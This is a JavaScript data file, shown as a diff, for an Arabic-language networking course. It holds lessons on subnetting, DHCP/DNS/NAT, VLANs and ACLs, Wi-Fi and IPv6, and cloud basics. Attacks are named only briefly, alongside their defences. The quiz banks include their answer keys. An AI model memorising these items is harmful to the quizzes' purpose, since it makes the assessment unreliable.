+{t:'in',q:'ما اسم الموصل المستخدم في كابلات Ethernet؟',a:['rj45','rj-45','8p8c'],ph:'RJ..',e:'RJ45.'},
+{t:'in',q:'ما اختصار تمرير الكهرباء عبر كابل الشبكة؟',a:['poe'],ph:'3 أحرف',e:'Power over Ethernet.'},
+{t:'tf',q:'الألياف الضوئية تتأثر بالتداخل الكهرومغناطيسي مثل النحاس.',a:false,e:'تنقل الضوء فلا تتأثر.'},
+{t:'tf',q:'إغراق جدول MAC قد يجعل الـ Switch يتصرف مثل Hub.',a:true,e:'MAC Flooding.'},
+{t:'ord',q:'رتّب الأجهزة حسب طبقة OSI من الأدنى',o:['Hub','Switch','Router'],e:'1، 2، 3.'},
+{sc:1,q:'منفذ شبكة في غرفة الانتظار متصل بشبكة الشركة الداخلية. ما الإجراء الأفضل؟',o:['تركه','تعطيله أو وضعه في VLAN للضيوف مع 802.1X','تغيير لون الكابل','رفع السرعة'],a:1,e:'المنافذ المكشوفة مدخل مادي للمهاجم.'},
+['أي أمر يعرض جدول ARP في ويندوز ولينكس؟',['arp -a','ping','ls','dir'],0,'arp -a.']]},
+
+{id:'net-ip',t:'عنونة IPv4 والشبكات الفرعية',sub:'تركيب العنوان والنظام الثنائي، القناع وCIDR، العناوين الخاصة والخاصة جداً، الفئات، حساب Subnetting خطوة بخطوة، وVLSM.',vids:NV([10,13],[15,19],[6,13]),
+pages:[
+{h:'تركيب عنوان IPv4',b:`<p>عنوان IPv4 = 32 بت، مقسمة إلى 4 أجزاء (Octets) كل جزء 8 بت من 0 إلى 255:<\/p>
+<pre>192      .168      .1        .10
+11000000 .10101000 .00000001 .00001010<\/pre>
+${cmp(['قيمة البت','128','64','32','16','8','4','2','1'],[['192 =','1','1','0','0','0','0','0','0'],['168 =','1','0','1','0','1','0','0','0']])}
+<p>لتحويل رقم للثنائي: اطرح أكبر قيمة ممكنة وضع 1 مكانها. 192 = 128 + 64.<\/p>
+<p>العنوان قسمان: <b>جزء الشبكة<\/b> (اسم الشارع) و<b>جزء الجهاز<\/b> (رقم البيت). والقناع هو الذي يحدد الحد بينهما.<\/p>`},
+{h:'القناع و CIDR',b:`${cmp(['CIDR','القناع','عدد العناوين','أجهزة قابلة للاستخدام'],[['/8','255.0.0.0','16,777,216','16,777,214'],['/16','255.255.0.0','65,536','65,534'],['/24','255.255.255.0','256','254'],['/25','255.255.255.128','128','126'],['/26','255.255.255.192','64','62'],['/27','255.255.255.224','32','30'],['/28','255.255.255.240','16','14'],['/30','255.255.255.252','4','2 (روابط بين راوترين)']])}
+<p>القاعدة: الأجهزة = 2<sup>(32 − CIDR)<\/sup> − 2. نطرح 2 لأن أول عنوان هو <b>عنوان الشبكة<\/b> وآخر عنوان هو <b>عنوان البث Broadcast<\/b>.<\/p>`},
+{h:'العناوين الخاصة والخاصة جداً',b:`${cmp(['النطاق','الاستخدام'],[['10.0.0.0/8','خاص (شركات كبيرة)'],['172.16.0.0/12','خاص (من 172.16 إلى 172.31)'],['192.168.0.0/16','خاص (البيوت)'],['127.0.0.0/8','Loopback: الجهاز نفسه (127.0.0.1)'],['169.254.0.0/16','APIPA: لم يحصل على عنوان من DHCP!'],['0.0.0.0','كل الواجهات / غير محدد'],['255.255.255.255','بث لكل الشبكة المحلية']])}
+<p>العناوين الخاصة <b>لا تُوجّه في الإنترنت<\/b>؛ تخرج عبر NAT بعنوان عام واحد.<\/p>
+${tip('رأيت 169.254.x.x على جهاز؟ معناها أن DHCP لا يعمل أو الكابل مفصول. تشخيص سريع ومهم.')}
+${cmp(['الفئة القديمة','أول جزء','القناع الافتراضي'],[['A','1-126','/8'],['B','128-191','/16'],['C','192-223','/24'],['D','224-239','بث متعدد Multicast'],['E','240-255','تجريبي']])}`},
+{h:'Subnetting خطوة بخطوة',b:`${dg(SVG_SUB,'تقسيم 192.168.10.0/24 إلى 4 شبكات /26')}
+<p><b>المسألة:<\/b> عندك 192.168.10.0/24 وتريد 4 شبكات منفصلة (موظفون، ضيوف، كاميرات، خوادم).<\/p>
+${steps(['كم بت تستعير؟ 2<sup>n<\/sup> ≥ 4 ← n = 2. القناع الجديد /24+2 = /26.','حجم القفزة Block Size = 256 − 192 = 64 (أو 2<sup>(32−26)<\/sup>).','الشبكات تبدأ كل 64: ‎.0 و ‎.64 و ‎.128 و ‎.192.','لكل شبكة: الأول عنوان الشبكة، والأخير قبل التالية هو البث، وما بينهما للأجهزة.','مثال الشبكة الثانية: الشبكة ‎.64، الأجهزة ‎.65 – ‎.126، البث ‎.127.'])}
+${note('سؤال سريع: إلى أي شبكة ينتمي 192.168.10.150/26؟ القفزات 0، 64، 128، 192 ← 150 بين 128 و191، فالشبكة 192.168.10.128 والبث 192.168.10.191.')}`},
+{h:'VLSM: أقنعة بأحجام مختلفة',b:`<p>بدل تقسيم متساوٍ يهدر العناوين، <b>VLSM<\/b> يعطي كل شبكة ما تحتاجه. ابدأ دائماً بالأكبر:<\/p>
+${cmp(['الشبكة','تحتاج','القناع','النطاق'],[['الموظفون','100 جهاز','/25 (126)','192.168.10.0 – .127'],['الضيوف','50 جهازاً','/26 (62)','192.168.10.128 – .191'],['الكاميرات','20 جهازاً','/27 (30)','192.168.10.192 – .223'],['رابط بين راوترين','2','/30 (2)','192.168.10.224 – .227']])}
+${tip('التقسيم ليس للتنظيم فقط بل للأمن: الكاميرات (أجهزة IoT ضعيفة) في شبكة منفصلة لا تصل للخوادم. هذا هو «التجزئة Segmentation».')}`}],
+bank:[
+['كم بت في عنوان IPv4؟',['16','32','48','128'],1,'32.'],
+['كم جهازاً قابلاً للاستخدام في /24؟',['256','254','255','252'],1,'256 − 2.'],
+['كم جهازاً في /26؟',['64','62','30','126'],1,'2^6 − 2.'],
+['كم جهازاً في /30؟',['4','2','6','0'],1,'لروابط النقطة للنقطة.'],
+['ما القناع المقابل لـ /27؟',['255.255.255.224','255.255.255.192','255.255.255.240','255.255.255.128'],0,'224.'],
+['أي عنوان خاص؟',['8.8.8.8','172.20.5.1','1.1.1.1','200.10.10.1'],1,'ضمن 172.16/12.'],
+['جهاز حصل على 169.254.33.7. ماذا يعني؟',['متصل بالإنترنت','لم يحصل على عنوان من DHCP','عنوان عام','خادم DNS'],1,'APIPA.'],
+['ما عنوان البث في 192.168.1.0/24؟',['192.168.1.0','192.168.1.1','192.168.1.255','255.255.255.0'],2,'آخر عنوان.'],
+['إلى أي شبكة ينتمي 10.0.0.70/26؟',['10.0.0.0','10.0.0.64','10.0.0.128','10.0.0.192'],1,'القفزة 64.'],
+{t:'in',q:'حوّل 192 إلى النظام الثنائي (8 بت)',a:['11000000'],ph:'8 أرقام',e:'128+64.'},
+{t:'in',q:'ما عنوان الـ Loopback الشهير؟',a:['127.0.0.1'],ph:'IP',e:'الجهاز نفسه.'},
+{t:'tf',q:'العناوين الخاصة مثل 192.168.x.x تُوجّه مباشرة في الإنترنت.',a:false,e:'تحتاج NAT.'},
+{t:'tf',q:'في VLSM نبدأ التقسيم بالشبكة الأكبر.',a:true,e:'لتجنب التداخل والهدر.'},
+{t:'ord',q:'رتّب خطوات حل Subnetting',o:['حدد عدد الشبكات أو الأجهزة المطلوبة','احسب البتات المستعارة والقناع الجديد','احسب حجم القفزة','اكتب نطاق كل شبكة (شبكة، أجهزة، بث)'],e:'نفس الخطوات لكل مسألة.'},
+{sc:1,q:'شركة تريد فصل كاميرات المراقبة عن الخوادم لأن الكاميرات ضعيفة أمنياً. ما الحل الشبكي؟',o:['وضعها في نفس الشبكة','شبكة فرعية أو VLAN منفصلة مع قواعد جدار ناري بينها','إطفاء الكاميرات','زيادة سرعة الإنترنت'],a:1,e:'التجزئة تمنع الانتقال الجانبي.'},
+['العنوان 172.32.1.1:',['خاص','عام','Loopback','APIPA'],1,'الخاص ينتهي عند 172.31.']]},
+
+{id:'net-svc',t:'خدمات الشبكة: DHCP وDNS وNAT والتوجيه',sub:'كيف يحصل جهازك على عنوان (DORA)، رحلة استعلام DNS وأنواع السجلات، NAT وPAT، أساسيات التوجيه، وأدوات التشخيص.',vids:NV([14,18],null,[14,17]),
+pages:[
+{h:'DHCP: عنوان تلقائي',b:`${flow(['Discover','Offer','Request','Acknowledge'],0)}
+<p>عندما تتصل بالشبكة يرسل جهازك بثاً <b>Discover<\/b>، يرد الخادم بـ <b>Offer<\/b>، تطلب العنوان بـ <b>Request<\/b>، فيؤكد بـ <b>ACK<\/b>. اختصارها <b>DORA<\/b> على منافذ UDP 67/68.<\/p>
+<p>يعطيك: عنوان IP، القناع، البوابة الافتراضية، خوادم DNS، ومدة الإيجار Lease.<\/p>
+${warn('هجمات DHCP: خادم DHCP مزيف Rogue يعطي الضحايا بوابة المهاجم (MITM)، وDHCP Starvation يستنزف كل العناوين. الدفاع: DHCP Snooping في الـ Switch.')}`},
+{h:'DNS: دليل هاتف الإنترنت',b:`${steps(['تكتب example.com، يسأل جهازك ذاكرته المؤقتة ثم ملف hosts.','يسأل الـ Resolver (خادم DNS لمزودك أو 8.8.8.8).','الـ Resolver يسأل خادم الجذر Root: «اسأل خادم .com».','يسأل خادم .com: «اسأل خادم example.com».','الخادم المسؤول Authoritative يرد بالعنوان، ويُخزن مؤقتاً حسب TTL.'])}
+${cmp(['السجل','المعنى'],[['A / AAAA','اسم ← IPv4 / IPv6'],['CNAME','اسم مستعار لاسم آخر'],['MX','خادم البريد'],['TXT','نصوص (SPF وDKIM لحماية البريد)'],['NS','الخوادم المسؤولة عن النطاق'],['PTR','عكسي: IP ← اسم']])}
+${note('أمنياً: DNS كنز للاستطلاع (النطاقات الفرعية)، ويُستغل في التسميم Cache Poisoning والأنفاق DNS Tunneling لتهريب البيانات. DNSSEC يوقّع الردود، وDoH يشفرها.')}`},
+{h:'NAT و PAT',b:`${dg(SVG_NAT,'الراوتر يترجم العناوين الخاصة إلى عنوان عام')}
+${cmp(['النوع','الفكرة'],[['Static NAT','عنوان خاص ↔ عنوان عام ثابت (لخادم يجب الوصول إليه)'],['Dynamic NAT','من مجموعة عناوين عامة'],['PAT / NAT Overload','كل الأجهزة خلف عنوان عام واحد بمنافذ مختلفة (بيتك)'],['Port Forwarding','وجّه منفذاً عاماً لجهاز داخلي']])}
+<p>NAT ليس جداراً نارياً لكنه يخفي الأجهزة الداخلية. أما Port Forwarding فيكشف الجهاز الداخلي للإنترنت، فاستخدمه بحذر.<\/p>`},
+{h:'أساسيات التوجيه',b:`<p>الراوتر ينظر لعنوان الوجهة ويبحث في <b>جدول التوجيه<\/b> عن أطول تطابق، وإن لم يجد يرسل للبوابة الافتراضية.<\/p>
+${cmp(['النوع','مثال'],[['متصل مباشرة Connected','الشبكات على منافذه'],['ثابت Static','يكتبه المدير يدوياً'],['افتراضي Default 0.0.0.0/0','كل ما لا تعرفه أرسله للمزود'],['ديناميكي','RIP، OSPF، EIGRP داخل المؤسسة، وBGP بين مزودي الإنترنت']])}
+<p><b>TTL<\/b> في الحزمة ينقص 1 عند كل راوتر، وعند الصفر تُرمى ويُرسل ICMP. هكذا يعمل traceroute.<\/p>`},
+{h:'أدوات التشخيص',b:`${cmp(['الأداة','الاستخدام'],[['ping','هل الجهاز يرد؟ (ICMP Echo)'],['traceroute / tracert','المسار قفزة بقفزة'],['ipconfig /all أو ip a','إعدادات الجهاز'],['nslookup / dig','اختبار DNS'],['netstat / ss','الاتصالات والمنافذ'],['arp -a','جدول ARP'],['Wireshark / tcpdump','التقاط الحزم وتحليلها']])}
+${steps(['الطبقة 1: هل الكابل متصل والضوء يعمل؟','ping 127.0.0.1: هل بطاقة الشبكة تعمل؟','ping البوابة: هل الشبكة المحلية تعمل؟','ping 8.8.8.8: هل الإنترنت يصل؟','ping google.com: هل DNS يعمل؟'])}
+${tip('إذا نجح ping 8.8.8.8 وفشل ping google.com، فالمشكلة في DNS وليس في الإنترنت.')}`}],
+bank:[
+['ما ترتيب رسائل DHCP؟',['DORA','ARP','SYN','TTL'],0,'Discover, Offer, Request, Acknowledge.'],
+['على أي منافذ يعمل DHCP؟',['UDP 67/68','TCP 80','TCP 22','UDP 53'],0,'67 للخادم و68 للعميل.'],
+['أي سجل DNS يحدد خادم البريد؟',['A','MX','CNAME','PTR'],1,'Mail Exchanger.'],
+['أي سجل DNS يربط الاسم بعنوان IPv6؟',['A','AAAA','NS','TXT'],1,'AAAA.'],
+['ما الذي يسمح لكل أجهزة بيتك بمشاركة عنوان عام واحد؟',['DHCP','PAT/NAT Overload','DNS','ARP'],1,'بالمنافذ.'],
+['البروتوكول الذي يربط مزودي الإنترنت ببعضهم:',['RIP','OSPF','BGP','ARP'],2,'Border Gateway Protocol.'],
+['نجح ping 8.8.8.8 وفشل ping google.com. أين المشكلة؟',['الكابل','DNS','بطاقة الشبكة','الكهرباء'],1,'الاسم لا يُترجم.'],
+['خادم DHCP مزيف في الشبكة يؤدي إلى:',['تسريع الشبكة','توجيه الضحايا عبر بوابة المهاجم','لا شيء','تشفير الحركة'],1,'Rogue DHCP.'],
+{t:'in',q:'ما الأمر في ويندوز الذي يعرض كل إعدادات الشبكة؟',a:['ipconfig /all','ipconfig/all'],ph:'ipconfig ...',e:'ipconfig /all.'},
+{t:'in',q:'اكتب المسار الافتراضي Default Route بصيغة CIDR',a:['0.0.0.0/0'],ph:'x.x.x.x/x',e:'كل العناوين.'},
+{t:'tf',q:'TTL ينقص بواحد عند كل راوتر.',a:true,e:'ويعتمد عليه traceroute.'},
+{t:'tf',q:'NAT يغني تماماً عن الجدار الناري.',a:false,e:'يخفي فقط ولا يفحص.'},
+{t:'ord',q:'رتّب رحلة استعلام DNS',o:['ذاكرة الجهاز وملف hosts','الـ Resolver','خادم الجذر Root','خادم .com','الخادم المسؤول عن النطاق'],e:'ثم يُخزن الرد مؤقتاً.'},
+{sc:1,q:'موظف يشتكي أن الإنترنت لا يعمل، وعنوانه 169.254.10.3. ما أول ما تتحقق منه؟',o:['DNS','خادم DHCP أو اتصال الكابل','متصفحه','كلمة مرور البريد'],a:1,e:'APIPA = لم يصله DHCP.'},
+['أداة لالتقاط الحزم وتحليلها رسومياً:',['Wireshark','ping','nano','tracert'],0,'Wireshark.']]},
+
+{id:'net-sw',t:'التبديل والتوجيه المتقدم وأمن الشبكة',sub:'إعداد الراوتر الأساسي، VLAN والتوجيه بينها، STP، EtherChannel، Port Security، قوائم ACL، بروتوكولات التوجيه، وتأمين الأجهزة.',vids:NV(null,[20,24],[14,38]),
+pages:[
+{h:'VLAN: شبكات منطقية على نفس الـ Switch',b:`<p><b>VLAN<\/b> تقسم Switch واحداً إلى عدة شبكات معزولة، كأنها أجهزة منفصلة. الموظفون في VLAN 10، الضيوف في VLAN 20، والكاميرات في VLAN 30.<\/p>
+${cmp(['المفهوم','المعنى'],[['Access Port','منفذ لجهاز واحد ينتمي لـ VLAN واحدة'],['Trunk Port','منفذ يحمل عدة VLANs بين الـ Switches بوسم 802.1Q'],['Native VLAN','VLAN بلا وسم على الـ Trunk'],['Inter-VLAN Routing','الأجهزة في VLANs مختلفة تحتاج Router أو Switch طبقة 3 لتتحدث']])}
+${warn('هجوم VLAN Hopping: القفز إلى VLAN أخرى عبر Switch Spoofing أو الوسم المزدوج. الدفاع: عطّل DTP، غيّر Native VLAN عن 1، ولا تستخدم VLAN 1 للأجهزة.')}`},
+{h:'STP و EtherChannel',b:`<p>الروابط المكررة بين الـ Switches تمنح احتياطاً، لكنها تسبب <b>حلقات Loop<\/b> تملأ الشبكة ببث لا ينتهي (Broadcast Storm). <b>STP<\/b> يغلق الروابط الزائدة ويفتحها عند الحاجة، ويختار <b>Root Bridge<\/b>.<\/p>
+<p><b>EtherChannel<\/b> يجمع عدة كابلات فيزيائية في رابط منطقي واحد: سرعة أعلى واحتياط.<\/p>
+${note('أمنياً: مهاجم يرسل BPDU ليصبح Root Bridge فتمر الحركة عبره. الدفاع: BPDU Guard وRoot Guard على منافذ المستخدمين.')}`},
+{h:'Port Security و 802.1X',b:`<pre>interface fa0/5
+ switchport mode access
+ switchport port-security
+ switchport port-security maximum 1
+ switchport port-security mac-address sticky
+ switchport port-security violation shutdown<\/pre>
+<p>هذا الإعداد في Cisco يسمح بجهاز واحد على المنفذ، ويتذكر عنوانه، ويغلق المنفذ إذا وُصل جهاز آخر.<\/p>
+${cmp(['حماية الـ Switch','ضد'],[['Port Security','MAC Flooding وتوصيل أجهزة غريبة'],['DHCP Snooping','خوادم DHCP المزيفة'],['Dynamic ARP Inspection','ARP Spoofing'],['802.1X','أي جهاز غير مصادق (يحتاج اسم مستخدم أو شهادة)']])}`},
+{h:'قوائم التحكم ACL',b:`<p><b>ACL<\/b> قواعد على الراوتر تسمح أو تمنع الحركة، تُقرأ من الأعلى للأسفل وأول تطابق يُطبق، وفي النهاية <b>منع ضمني لكل شيء implicit deny<\/b>.<\/p>
+<pre>access-list 110 permit tcp 192.168.20.0 0.0.0.255 host 10.0.0.5 eq 443
+access-list 110 deny   ip  192.168.20.0 0.0.0.255 10.0.0.0 0.0.0.255
+access-list 110 permit ip any any<\/pre>
+${cmp(['النوع','يفحص'],[['Standard (1-99)','عنوان المصدر فقط؛ ضعه قرب الوجهة'],['Extended (100-199)','المصدر والوجهة والبروتوكول والمنفذ؛ ضعه قرب المصدر']])}
+<p>الـ <b>Wildcard Mask<\/b> عكس القناع: 0.0.0.255 تعني «أي قيمة في الجزء الأخير».<\/p>`},
+{h:'بروتوكولات التوجيه والاحتياط',b:`${cmp(['البروتوكول','النوع','المقياس'],[['RIP','Distance Vector','عدد القفزات (حد 15)'],['OSPF','Link State، معيار مفتوح','التكلفة حسب السرعة'],['EIGRP','هجين، من Cisco','عرض النطاق والتأخير'],['BGP','Path Vector بين الأنظمة المستقلة','سياسات ومسارات']])}
+<p><b>بروتوكولات احتياط البوابة FHRP<\/b> مثل HSRP وVRRP تجعل راوترين يتشاركان عنواناً افتراضياً: إذا تعطل الأول يكمل الثاني.<\/p>
+${warn('فعّل المصادقة في بروتوكولات التوجيه (OSPF Authentication)، وإلا يحقن المهاجم مسارات مزيفة توجه الحركة إليه.')}`},
+{h:'تأمين أجهزة الشبكة',b:`${steps(['غيّر كلمات المرور الافتراضية واستخدم enable secret المشفرة.','استخدم SSH وعطّل Telnet للإدارة.','رسالة تحذير Banner قانونية عند الدخول.','حدد من يدير الجهاز بـ ACL على خطوط VTY.','فعّل NTP ليكون الوقت دقيقاً في السجلات، وSyslog لإرسالها مركزياً.','احفظ نسخة من الإعدادات (Backup) دورياً.','عطّل الخدمات غير المستخدمة مثل CDP على المنافذ الخارجية.'])}
+<pre>hostname R1
+enable secret Str0ng!Pass
+ip domain-name lab.local
+crypto key generate rsa modulus 2048
+line vty 0 4
+ transport input ssh
+ login local<\/pre>`}],
+bank:[
+['ما وظيفة VLAN؟',['زيادة سرعة الإنترنت','تقسيم Switch واحد إلى شبكات منطقية معزولة','تشفير الحركة','توزيع العناوين'],1,'عزل منطقي.'],
+['المنفذ الذي يحمل عدة VLANs بين الـ Switches:',['Access','Trunk','Console','Loopback'],1,'802.1Q.'],
+['ما الذي يمنع الحلقات بين الـ Switches؟',['STP','DHCP','NAT','DNS'],0,'Spanning Tree.'],
+['ماذا يحدث في نهاية كل ACL؟',['سماح ضمني لكل شيء','منع ضمني لكل شيء','لا شيء','إعادة تشغيل'],1,'implicit deny.'],
+['الـ Extended ACL يوضع عادة:',['قرب الوجهة','قرب المصدر','في الإنترنت','لا يهم'],1,'يمنع الحركة مبكراً.'],
+['أي ميزة تحمي من خوادم DHCP المزيفة؟',['DHCP Snooping','STP','VTP','NAT'],0,'تثق بمنافذ محددة فقط.'],
+['أي بروتوكول توجيه مقياسه عدد القفزات وحده 15؟',['OSPF','RIP','BGP','EIGRP'],1,'RIP.'],
+['للإدارة الآمنة للراوتر نستخدم:',['Telnet','SSH','HTTP','FTP'],1,'مشفر.'],
+{t:'in',q:'ما الـ Wildcard المقابل للقناع 255.255.255.0؟',a:['0.0.0.255'],ph:'x.x.x.x',e:'عكس القناع.'},
+{t:'in',q:'ما رقم المعيار الذي يوسم إطارات الـ VLAN على الـ Trunk؟',a:['802.1q','8021q'],ph:'802...',e:'802.1Q.'},
+{t:'tf',q:'الأجهزة في VLANs مختلفة تتواصل مباشرة دون Router.',a:false,e:'تحتاج Inter-VLAN Routing.'},
+{t:'tf',q:'ACL تُقرأ من الأعلى وأول قاعدة تتطابق تُطبق.',a:true,e:'الترتيب مهم جداً.'},
+{t:'ord',q:'رتّب خطوات تفعيل SSH على راوتر Cisco',o:['hostname','ip domain-name','crypto key generate rsa','line vty: transport input ssh'],e:'المفاتيح تحتاج اسماً ونطاقاً.'},
+{sc:1,q:'شخص وصل حاسوبه بمنفذ مكتب زميله فأُغلق المنفذ تلقائياً. ما الميزة التي فعلت ذلك؟',o:['STP','Port Security بوضع shutdown','DHCP','NAT'],a:1,e:'MAC مختلف عن المسجل.'},
+['أي بروتوكول يجعل راوترين يتشاركان بوابة افتراضية للاحتياط؟',['HSRP/VRRP','ARP','DNS','SNMP'],0,'FHRP.']]},
+
+{id:'net-wl',t:'اللاسلكي وIPv6 والسحابة',sub:'معايير Wi-Fi والترددات، تشفير WPA2/WPA3 وهجماته، IPv6 وأشكاله، الافتراضية وSDN، الحوسبة السحابية، ومراقبة الشبكة SNMP وSyslog.',vids:NV([19,35],[6,10],[39,51]),
+pages:[
+{h:'معايير Wi-Fi',b:`${fig('wifi','شعار Wi-Fi')}
+${cmp(['المعيار','الاسم','التردد','أقصى سرعة نظرية'],[['802.11n','Wi-Fi 4','2.4 / 5 GHz','600 Mbps'],['802.11ac','Wi-Fi 5','5 GHz','~3.5 Gbps'],['802.11ax','Wi-Fi 6/6E','2.4 / 5 / 6 GHz','~9.6 Gbps'],['802.11be','Wi-Fi 7','2.4 / 5 / 6 GHz','~46 Gbps']])}
+<p><b>2.4 GHz<\/b>: مدى أبعد واختراق للجدران، لكن أبطأ وأكثر ازدحاماً (القنوات غير المتداخلة 1 و6 و11). <b>5 و6 GHz<\/b>: أسرع، مدى أقصر.<\/p>
+<p><b>SSID<\/b> اسم الشبكة، و<b>BSSID<\/b> عنوان MAC لنقطة الوصول.<\/p>`},
+{h:'أمن الشبكات اللاسلكية',b:`${cmp(['التشفير','الحالة'],[['مفتوحة','لا تشفير؛ أي شخص قريب يرى الحركة'],['WEP','مكسور تماماً خلال دقائق'],['WPA2-Personal (PSK)','جيد مع كلمة مرور طويلة؛ المصافحة قابلة للكسر بالقاموس'],['WPA2/3-Enterprise','كل مستخدم بحسابه عبر RADIUS و802.1X'],['WPA3','SAE يمنع كسر المصافحة دون اتصال؛ الأفضل حالياً']])}
+${cmp(['الهجوم','الفكرة'],[['Evil Twin','نقطة وصول مزيفة بنفس الاسم لاعتراض الضحايا'],['Deauthentication','طرد الأجهزة لالتقاط المصافحة أو التعطيل'],['WPS PIN','تخمين الرقم المكون من 8 أرقام'],['Rogue AP','موظف يركب نقطة وصول بلا إذن داخل الشركة']])}
+${tip('في البيت: WPA3 أو WPA2 بكلمة مرور طويلة، عطّل WPS، وغيّر كلمة مرور لوحة إدارة الراوتر الافتراضية.')}`},
+{h:'IPv6',b:`${fig('ipv6h','ترويسة IPv6: أبسط من IPv4 وعناوين 128 بت')}
+<p>عناوين IPv4 نفدت (4.3 مليار فقط). <b>IPv6<\/b> بطول <b>128 بت<\/b> يكتب ست عشرياً: <code>2001:0db8:0000:0000:0000:0000:0000:0001<\/code> ويُختصر <code>2001:db8::1<\/code>.<\/p>
+${cmp(['النوع','البادئة','المعنى'],[['Global Unicast','2000::/3','عام في الإنترنت'],['Link-Local','fe80::/10','داخل الشبكة المحلية فقط، تلقائي'],['Unique Local','fc00::/7','يشبه العناوين الخاصة'],['Loopback','::1','الجهاز نفسه'],['Multicast','ff00::/8','لا يوجد Broadcast في IPv6']])}
+<p>قواعد الاختصار: احذف الأصفار البادئة في كل مجموعة، واستبدل أطول سلسلة مجموعات صفرية بـ <code>::<\/code> مرة واحدة فقط. وARP يحل محله <b>NDP<\/b>، ويحصل الجهاز على عنوانه ذاتياً بـ <b>SLAAC<\/b>.<\/p>
+${warn('كثير من الشبكات تراقب IPv4 وتنسى IPv6 المفعّل تلقائياً، فيستغله المهاجم (مثل هجمات mitm6). راقب الاثنين أو عطّل ما لا تستخدمه.')}`},
+{h:'الافتراضية و SDN',b:`<p><b>الافتراضية Virtualization<\/b> تشغّل عدة أجهزة وهمية على جهاز فعلي عبر <b>Hypervisor<\/b>:<\/p>
+${cmp(['النوع','مثال'],[['Type 1 على العتاد مباشرة','VMware ESXi، Hyper-V، Proxmox'],['Type 2 فوق نظام تشغيل','VirtualBox، VMware Workstation'],['حاويات Containers','Docker: تشارك نواة النظام، أخف من الأجهزة الوهمية']])}
+<p><b>SDN<\/b> يفصل «عقل» الشبكة (Control Plane) عن «يدها» (Data Plane)، فتُدار مئات الأجهزة من مركز واحد ببرمجيات.<\/p>
+${tip('مختبرك المنزلي: VirtualBox + Kali + Metasploitable + ويندوز، في شبكة Host-Only معزولة عن بيتك.')}`},
+{h:'الحوسبة السحابية',b:`${cmp(['النموذج','أنت تدير','مثال'],[['IaaS','نظام التشغيل والتطبيقات والبيانات','AWS EC2، Azure VM'],['PaaS','التطبيق والبيانات فقط','Heroku، App Engine'],['SaaS','البيانات واستخدامك فقط','Gmail، Microsoft 365']])}
+${cmp(['النشر','المعنى'],[['عامة Public','مشتركة عند مزود'],['خاصة Private','لمؤسسة واحدة'],['هجينة Hybrid','مزيج'],['مجتمعية Community','لعدة مؤسسات بأهداف مشتركة']])}
+${note('نموذج المسؤولية المشتركة: المزود يؤمن «السحابة نفسها»، وأنت تؤمن «ما تضعه فيها». أغلب تسريبات السحابة سببها إعداد خاطئ من العميل، مثل حاوية تخزين S3 مفتوحة للعامة.')}`},
+{h:'مراقبة الشبكة',b:`${cmp(['الأداة','الوظيفة'],[['SNMP','مراقبة حالة الأجهزة؛ v3 فقط مشفر، وv1/v2c بكلمة community مثل public'],['Syslog (UDP 514)','إرسال السجلات لخادم مركزي'],['NetFlow','ملخص من تحدث مع من وكم'],['NTP','توحيد الوقت؛ أساسي لربط الأحداث في التحقيق'],['CDP / LLDP','اكتشاف الأجهزة المجاورة؛ عطّله على المنافذ الخارجية لأنه يكشف معلومات']])}
+${steps(['ثبّت Wireshark وافتح موقعاً: لاحظ DNS ثم المصافحة ثم TLS.','حل غرف TryHackMe: Intro to Networking وWireshark 101.','استخدم Cisco Packet Tracer لتطبيق VLAN وACL وOSPF.','تدرّب على Subnetting يومياً حتى تحلها ذهنياً.'])}`}],
+bank:[
+['أي تشفير لاسلكي مكسور تماماً ولا يجب استخدامه؟',['WPA3','WPA2','WEP','WPA2-Enterprise'],2,'WEP.'],
+['أي تردد Wi-Fi يقطع مسافات أبعد ويخترق الجدران أفضل؟',['2.4 GHz','5 GHz','6 GHz','60 GHz'],0,'لكنه أبطأ.'],
+['نقطة وصول مزيفة بنفس اسم شبكة حقيقية:',['Evil Twin','WPS','SSID','BSSID'],0,'لاعتراض الضحايا.'],
+['كم بت في عنوان IPv6؟',['32','64','128','256'],2,'128.'],
+['عنوان IPv6 الذي يبدأ بـ fe80 هو:',['Global','Link-Local','Multicast','Loopback'],1,'داخل الشبكة المحلية.'],
+['ما عنوان Loopback في IPv6؟',['::1','127.0.0.1','fe80::1','ff02::1'],0,'::1.'],
+['ما الذي يحل محل ARP في IPv6؟',['DHCP','NDP','DNS','NAT'],1,'Neighbor Discovery.'],
+['Gmail مثال على:',['IaaS','PaaS','SaaS','On-Premise'],2,'برنامج كخدمة.'],
+['VirtualBox Hypervisor من النوع:',['Type 1','Type 2','حاوية','SDN'],1,'يعمل فوق نظام تشغيل.'],
+{t:'in',q:'اختصر العنوان 2001:0db8:0000:0000:0000:0000:0000:0001',a:['2001:db8::1'],ph:'2001:...',e:'احذف الأصفار واستخدم :: مرة واحدة.'},
+{t:'in',q:'أي إصدار من SNMP هو المشفر؟ (اكتب الرقم فقط)',a:['3','v3','snmpv3'],ph:'رقم',e:'SNMPv3.'},
+{t:'tf',q:'IPv6 يحتوي عناوين Broadcast مثل IPv4.',a:false,e:'يستخدم Multicast.'},
+{t:'tf',q:'في السحابة، تأمين البيانات التي تضعها فيها مسؤوليتك أنت.',a:true,e:'المسؤولية المشتركة.'},
+{t:'ord',q:'رتّب نماذج السحابة من الأكثر تحكماً للعميل إلى الأقل',o:['IaaS','PaaS','SaaS'],e:'كلما صعدت قلّت مسؤوليتك.'},
+{sc:1,q:'شركة سرّبت ملايين السجلات لأن حاوية تخزين سحابية كانت مفتوحة للعامة. على من تقع المسؤولية؟',o:['مزود السحابة','العميل الذي أخطأ في الإعداد','لا أحد','المستخدمين'],a:1,e:'إعداد الوصول مسؤولية العميل.'},
+['أي بروتوكول يوحد الوقت بين الأجهزة لربط السجلات في التحقيق؟',['NTP','FTP','SMTP','RDP'],0,'Network Time Protocol.']]}
+];
 {
 // ================= البيانات =================
 let tix=0;
